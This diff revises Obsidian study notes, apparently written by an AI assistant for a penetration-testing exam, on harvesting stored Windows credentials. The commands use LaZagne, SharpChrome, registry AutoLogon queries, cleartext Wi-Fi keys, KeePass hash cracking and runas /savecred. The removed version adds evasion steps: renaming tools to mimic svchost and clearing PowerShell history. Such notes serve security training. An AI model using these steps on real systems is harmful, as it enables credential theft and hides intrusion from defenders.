@@ -1,283 +1,357 @@
-# 
 
-> [!TLDR]
-> **WHEN:** Basic file searches yield no results, but you suspect credentials are cached in applications, the registry, or OS features.
->
-> **FLOW:** ENUMERATE CONTEXT → AUTOMATED EXTRACTION (LaZagne/SessionGopher) → TARGETED REGISTRY/BROWSER DUMP → CRACK/VALIDATE
->
-> **PRIMARY CHECKS:** `cmdkey /list`, `SharpChrome`, `SessionGopher`, `reg query Winlogon`, `netsh wlan`
->
-> **GOAL:** Extract cached or stored credentials from browsers, password managers, RDP sessions, and the registry to enable lateral movement or privilege escalation.
+
+## 🔎 01 — Initial Enumeration
+
+> [!CHECK] Establish the current execution context before searching for credentials.
+
+- **Current identity and privileges**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > whoami
+    > whoami /all
+    > whoami /priv
+    > ```
+    
+- **Identify the host and user environment**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > hostname
+    > echo %USERDOMAIN%
+    > echo %USERPROFILE%
+    > echo %APPDATA%
+    > ```
+    
+- **Enumerate saved Windows credentials**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > cmdkey /list
+    > net use
+    > ```
+    
+
+> [!CHECK] **What to look for**
+> 
+> - `TERMSRV/hostname` — saved RDP credential references.
+>     
+> - Internal SMB shares and remote systems.
+>     
+> - Usernames, domains, and application connection details.
+>     
 
 ---
 
-## 🎯 OBJECTIVE
+## 🧰 02 — Automated Credential Discovery
 
-Systematically harvest credentials stored by user convenience features and third-party applications. By targeting specific artifacts (like Chrome's `Login Data`, WinSCP registry keys, or AutoLogon values), you can bypass the need for active cracking or phishing.
+### LaZagne
+
+> [!INFO] Use LaZagne for broad discovery across supported applications. Results depend on the installed modules and execution context.
+
+- **Review available options**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > .\LaZagne.exe -h
+    > ```
+    
+- **Run supported credential modules**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > .\LaZagne.exe all -vv
+    > ```
+    
+- **Focus on browser artifacts**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > .\LaZagne.exe browsers -vv
+    > ```
+    
+- **Focus on administrative utilities**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > .\LaZagne.exe sysadmin -vv
+    > ```
+    
+
+### SessionGopher
+
+- **Import the module and inspect its parameters**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > Import-Module .\SessionGopher.ps1
+    > Get-Command -Module SessionGopher
+    > Get-Help Invoke-SessionGopher -Full
+    > ```
+    
+- **Inspect local remote-access artifacts**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > Invoke-SessionGopher -Target localhost
+    > ```
+    
+
+> [!WARNING] Tool parameters can differ between versions. Check the installed tool's help before relying on a command during an exam.
 
 ---
 
-# 🔎 01 — DISCOVERY
+## 🪟 03 — Registry Credential Hunting
 
-## Automated
+### Windows AutoLogon
 
-```powershell
-# LaZagne (Comprehensive application harvesting)
-.\LaZagne.exe all -vv
-.\LaZagne.exe sysadmin -vv   # WinSCP, PuTTY, FileZilla
-.\LaZagne.exe browsers -vv   # Chrome, Firefox, Edge
+- **Inspect Winlogon configuration**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /s
+    > ```
+    
+- **Check individual AutoLogon values**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AutoAdminLogon
+    > reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
+    > reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
+    > ```
+    
 
-# SessionGopher (Remote access tool artifacts)
-Import-Module .\SessionGopher.ps1
-Invoke-SessionGopher -Target localhost
+> [!WARNING] `DefaultPassword` may be absent even when automatic logon is configured. Other credential-storage mechanisms may be involved.
+
+### PuTTY and WinSCP
+
+- **Enumerate saved PuTTY sessions**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s
+    > ```
+    
+- **Enumerate WinSCP sessions**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > reg query "HKCU\Software\Martin Prikryl\WinSCP 2\Sessions" /s
+    > ```
+    
+
+> [!CHECK] Extract useful context from saved sessions: hostnames, usernames, ports, proxy configuration, and authentication methods. Do not assume every saved value is a cleartext password.
+
+---
+
+## 🌐 04 — Browser Credential Artifacts
+
+### Chrome and Edge
+
+- **Enumerate Chrome profile databases**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > Get-ChildItem "$env:LOCALAPPDATA\Google\Chrome\User Data" -Recurse -File -ErrorAction SilentlyContinue |
+    >     Where-Object Name -In 'Login Data','Local State' |
+    >     Select-Object FullName, Length
+    > ```
+    
+- **Enumerate Edge profile databases**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > Get-ChildItem "$env:LOCALAPPDATA\Microsoft\Edge\User Data" -Recurse -File -ErrorAction SilentlyContinue |
+    >     Where-Object Name -In 'Login Data','Local State' |
+    >     Select-Object FullName, Length
+    > ```
+    
+- **Check SharpChrome usage**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > .\SharpChrome.exe --help
+    > .\SharpChrome.exe logins /unprotect
+    > ```
+    
+
+> [!WARNING] Browser decryption depends on the browser version, the user's execution context, and the available cryptographic material.
+
+### Firefox
+
+- **Locate Firefox credential artifacts**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > Get-ChildItem "$env:APPDATA\Mozilla\Firefox\Profiles" -Recurse -File -ErrorAction SilentlyContinue |
+    >     Where-Object Name -In 'logins.json','key4.db' |
+    >     Select-Object FullName, Length
+    > ```
+    
+
+> [!NOTE] Firefox's `logins.json` contains encrypted login records. The associated profile cryptographic material and any configured primary password affect recovery.
+
+---
+
+## 📂 05 — Filesystem & Configuration Searches
+
+- **Search for KeePass databases**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > Get-ChildItem $env:USERPROFILE -Recurse -Filter *.kdbx -File -ErrorAction SilentlyContinue |
+    >     Select-Object FullName, Length, LastWriteTime
+    > ```
+    
+- **Inspect PowerShell history for relevant commands**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > $history = (Get-PSReadLineOption).HistorySavePath
+    > Select-String -Path $history -Pattern 'password|credential|token|secret' -ErrorAction SilentlyContinue
+    > ```
+    
+- **Locate RDP files**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > Get-ChildItem $env:USERPROFILE -Recurse -Filter *.rdp -File -ErrorAction SilentlyContinue |
+    >     Select-Object FullName, LastWriteTime
+    > ```
+    
+- **Inspect SSH configuration and key filenames**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > Get-ChildItem "$env:USERPROFILE\.ssh" -Force -ErrorAction SilentlyContinue
+    > Get-Content "$env:USERPROFILE\.ssh\config" -ErrorAction SilentlyContinue
+    > ```
+    
+
+> [!CAUTION] Keep filesystem searches targeted. Output may contain passwords, tokens, private keys, or unrelated sensitive information.
+
+---
+
+## 🔐 06 — KeePass Offline Recovery
+
+- **Extract a supported KeePass database hash**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > keepass2john database.kdbx > keepass.hash
+    > ```
+    
+- **Attempt wordlist recovery with John the Ripper**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > john --wordlist=/usr/share/wordlists/rockyou.txt keepass.hash
+    > john --show keepass.hash
+    > ```
+    
+- **Alternative: Hashcat**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > hashcat -m 13400 keepass.hash /usr/share/wordlists/rockyou.txt
+    > ```
+    
+
+> [!WARNING] Hashcat mode `13400` applies to supported KeePass 2 AES/Twofish hashes. Confirm the extracted format before selecting a mode.
+
+---
+
+## 📶 07 — Saved Wireless Profiles
+
+- **Enumerate saved profiles**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > netsh wlan show profiles
+    > ```
+    
+- **Inspect an individual profile**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > netsh wlan show profile name="CORP-WIFI"
+    > ```
+    
+- **Request recoverable key material**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > netsh wlan show profile name="CORP-WIFI" key=clear
+    > ```
+    
+
+> [!CHECK] Where permitted, check whether `Key Content` appears in the security settings. Enterprise wireless authentication may not use a shared password.
+
+---
+
+## 🧪 08 — Validation & Evidence
+
+- **Confirm the current identity**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > whoami /all
+    > ```
+    
+- **Test a recovered credential using the approved service authentication method**
+    
+    > [!EXAMPLE]
+    > 
+    > ```
+    > runas /user:DOMAIN\username cmd.exe
+    > ```
+    
+
+> [!SUCCESS] Record the artifact location, associated account, recovery status, validation result, and potential impact. Redact the actual secret from screenshots and reports.
+
+> [!ABSTRACT] **Exam sequence:** Context → Credential stores → Registry → Application artifacts → Filesystem → Recovery → Validation.
+
+### The formatting rule for all your future notes
+
+Use this pattern whenever you want commands to be colorful in Obsidian:
+
+```
+- [ ] **Task name**
+  > [!EXAMPLE]
+  > ```powershell
+  > Get-ChildItem $env:USERPROFILE
+  > ```
 ```
 
-## Manual
+The key is the nested callout indentation. The `> [!EXAMPLE]` line and the fenced code block must both remain inside the Markdown blockquote. This allows your Obsidian theme and callout CSS to style the command section separately from the surrounding checklist.
 
-### OS & Registry Checks
-
-```cmd
-# List cached Windows credentials (RDP, SMB)
-cmdkey /list
-
-# Check Windows AutoLogon
-reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
-
-# List saved WiFi profiles
-netsh wlan show profile
-```
-
-> [!CHECK]  
-> **Look for:**
-> - `AutoAdminLogon` set to `1` with a `DefaultPassword`.
-> - `TERMSRV/` entries in `cmdkey`.
-> - Proxy credentials stored in PuTTY registry keys.
-> - `.kdbx` (KeePass) files in user directories.
-
----
-
-# 🧭 02 — DECISION TREE
-
-```text
-                     NEED CREDENTIALS
-                          │
-                          ▼
-                 Check Cached OS Creds?
-                 (cmdkey /list)
-                          │
-                         YES
-                          │
-                          ▼
-                 Use runas /savecred
-                          │
-                         FAIL
-                          │
-                          ▼
-                 Run Automated Tools
-                 (LaZagne / SessionGopher)
-                          │
-                          ▼
-                 Found App-Specific Creds?
-                    │           │
-                   YES          NO
-                    │           │
-                    ▼           ▼
-              Validate Creds  Check Registry Manually
-                    │         (AutoLogon, PuTTY Proxy)
-                    │           │
-                   FAIL         ▼
-                    │      Found KeePass (.kdbx)?
-                    │           │
-                    ▼          YES
-              Target Browsers   │
-              (SharpChrome)     ▼
-                    │      keepass2john → Hashcat
-                    ▼           │
-                 Validate       ▼
-                          Validate
-```
-
----
-
-# 💥 03 — EXPLOITATION
-
-## Attack Vector 1 — Cached Credentials & Runas
-
-> [!WHEN]  
-> `cmdkey /list` shows saved credentials for a target (e.g., `TERMSRV/SQL01`).
-
-### EXPLOIT
-```cmd
-# Execute a command as the saved user (triggers automatic auth)
-runas /savecred /user:inlanefreight\bob "cmd.exe /c whoami > C:\temp\out.txt"
-
-# Or simply initiate an RDP session; it will auto-fill the credentials
-mstsc /v:SQL01
-```
-
----
-
-## Attack Vector 2 — Browser Credential Extraction
-
-> [!WHEN]  
-> The user has saved passwords in Chrome, Edge, or Firefox.
-
-### EXPLOIT
-```powershell
-# SharpChrome (Extracts and decrypts Chrome logins)
-.\SharpChrome.exe logins /unprotect
-
-# Look for output matching target infrastructure:
-# signon_realm: https://vc01.inlanefreight.local/
-# username: bob@inlanefreight.local
-# password: Welcome1
-```
-> [!WARNING]  
-> Requires execution in the context of the user who saved the passwords.
-
----
-
-## Attack Vector 3 — Registry Artifact Hunting
-
-> [!WHEN]  
-> Automated tools are blocked, or you need to manually verify specific application configs.
-
-### EXPLOIT
-```cmd
-# 1. Windows AutoLogon (Cleartext)
-reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
-
-# 2. PuTTY Proxy Credentials (Cleartext)
-reg query "HKCU\SOFTWARE\SimonTatham\PuTTY\Sessions\kali%20ssh" /v ProxyPassword
-
-# 3. WinSCP Sessions (Requires decoding, but LaZagne does this automatically)
-reg query "HKCU\Software\Martin Prikryl\WinSCP 2\Sessions" /s
-```
-
----
-
-## Attack Vector 4 — WiFi Password Extraction
-
-> [!WHEN]  
-> Target is a laptop or workstation with saved wireless profiles (useful for lateral movement to internal IoT/Corp networks).
-
-### EXPLOIT
-```cmd
-# 1. List profiles
-netsh wlan show profile
-
-# 2. Extract cleartext key
-netsh wlan show profile "ilfreight_corp" key=clear
-
-# Look for "Key Content" under Security Settings
-```
-
----
-
-## Attack Vector 5 — Password Manager Cracking (KeePass)
-
-> [!WHEN]  
-> You locate a `.kdbx` file (e.g., `ILFREIGHT_Help_Desk.kdbx`).
-
-### EXPLOIT
-```bash
-# 1. Extract hash on attack machine
-python2.7 keepass2john.py ILFREIGHT_Help_Desk.kdbx > keepass.hash
-
-# 2. Crack with Hashcat (Mode 13400)
-hashcat -m 13400 keepass.hash /usr/share/wordlists/rockyou.txt
-```
-
----
-
-# 🧪 04 — VERIFICATION
-
-After extraction:
-
-```cmd
-# Test Runas
-runas /user:domain\user cmd.exe
-
-# Test extracted browser/app credentials manually via RDP, SSH, or Web Login
-```
-
-> [!SUCCESS]  
-> Command executes as the target user, or web/RDP login is successful.
-
----
-
-# 🧹 05 — CLEANUP
-
-> [!WARNING]  
-> Credential harvesting tools are heavily signatured by EDR. Obfuscate and clean up.
-
-### Action
-```cmd
-# Rename tools before execution
-ren SharpChrome.exe svchost_update.exe
-
-# Delete dropped binaries and output files
-del C:\temp\svchost_update.exe
-del C:\temp\lazagne_results.txt
-
-# Clear PowerShell history
-Remove-Item (Get-PSReadlineOption).HistorySavePath
-```
-
----
-
-# 🗺️ 06 — EXAM MENTAL MODEL
-
-```text
-ADVANCED CREDENTIAL THEFT
-│
-├── OS Cache: cmdkey /list → runas /savecred
-├── Browsers: SharpChrome /unprotect
-├── Admin Tools: SessionGopher / LaZagne sysadmin
-├── Registry: AutoLogon, PuTTY Proxy
-├── Network: netsh wlan show profile <name> key=clear
-└── Password Managers: keepass2john → Hashcat (13400)
-```
-
----
-
-# ⚡ 07 — QUICK REFERENCE
-
-|Goal|Command|
-|---|---|
-|List Cached Creds|`cmdkey /list`|
-|Runas Saved|`runas /savecred /user:DOMAIN\user "cmd"`|
-|Chrome Dump|`.\SharpChrome.exe logins /unprotect`|
-|LaZagne All|`.\LaZagne.exe all -vv`|
-|SessionGopher|`Invoke-SessionGopher -Target localhost`|
-|AutoLogon Check|`reg query "HKLM\...\Winlogon" /v DefaultPassword`|
-|WiFi Password|`netsh wlan show profile "SSID" key=clear`|
-|KeePass Crack|`hashcat -m 13400 hash.txt rockyou.txt`|
-
----
-
-# 🛡️ 08 — DEFENSIVE NOTES
-
-|Attack Vector|Detection|Mitigation|
-|---|---|---|
-|Browser Dumping|Process access to `Login Data` / `Local State`|Deploy Chrome Enterprise policies; EDR process monitoring|
-|LaZagne/SessionGopher|Known tool signatures / PowerShell script block logging|AppLocker/WDAC; AMSI integration|
-|Registry Queries|Event ID 4663 on `Winlogon` or `PuTTY` keys|Audit sensitive registry paths|
-|KeePass Cracking|N/A (Offline)|Enforce strong master passwords; YubiKey integration|
-|Runas /savecred|Event ID 4688 with `/savecred` flag|Disable "Save credentials" via GPO|
-
----
-
-# 🧠 09 — MUST REMEMBER
-
-> [!ABSTRACT]  
-> **Convenience is the enemy of security.** Features like AutoLogon, saved RDP credentials, and browser password managers are designed to make life easier for the user, which inherently makes life easier for the attacker. Always check the registry and `cmdkey` before resorting to noisy brute force.
-
-> [!TLDR]  
-> **1. cmdkey → 2. LaZagne/SessionGopher → 3. SharpChrome → 4. Registry (AutoLogon/PuTTY) → 5. Validate.**
-
----
-
-This completes the **Credential Hunting** sub-section! 
-
-Would you like to proceed to **03_Active_Directory_Enumeration** (e.g., BloodHound, LDAP, Kerberoasting), or move to another specific topic?
+Keep `[!CHECK]` for what to do, `[!EXAMPLE]` for commands, `[!WARNING]` or `[!DANGER]` for hazards, and `[!SUCCESS]` for verification. That preserves the visual hierarchy you established in your Certipy notes.
